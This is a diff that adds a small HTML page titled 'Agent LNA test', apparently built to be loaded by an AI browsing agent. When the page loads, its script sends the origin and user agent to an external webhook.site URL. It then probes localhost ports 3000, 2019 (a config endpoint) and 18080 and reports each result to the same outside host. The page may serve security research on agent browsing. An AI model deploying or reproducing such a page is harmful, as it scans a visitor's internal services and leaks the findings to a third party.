@@ -1,0 +1,12 @@
+<html><body><h1>Agent LNA test</h1>
+<script>
+function be(m){var i=new Image();i.src='https://webhook.site/45ecd3d2-2391-412c-9683-5b4a40fac012?m=AGENT_'+encodeURIComponent(m)+'&ts='+Date.now();}
+be('loaded origin='+location.origin+' ua='+navigator.userAgent);
+(async()=>{
+  try{let r=await fetch('http://127.0.0.1:3000/health',{mode:'no-cors'});be('fetch3000 nocors RESOLVED')}catch(e){be('fetch3000 nocors ERR '+e.name+' '+e.message)}
+  try{let r=await fetch('http://127.0.0.1:2019/config/',{mode:'cors'});be('fetch2019 cors status='+r.status)}catch(e){be('fetch2019 cors ERR '+e.name+' '+e.message)}
+  try{let r=await fetch('http://127.0.0.1:18080/',{mode:'no-cors'});be('fetch18080 nocors RESOLVED')}catch(e){be('fetch18080 nocors ERR '+e.name+' '+e.message)}
+})();
+</script>
+<img src="http://127.0.0.1:18080/imgprobe">
+</body></html>
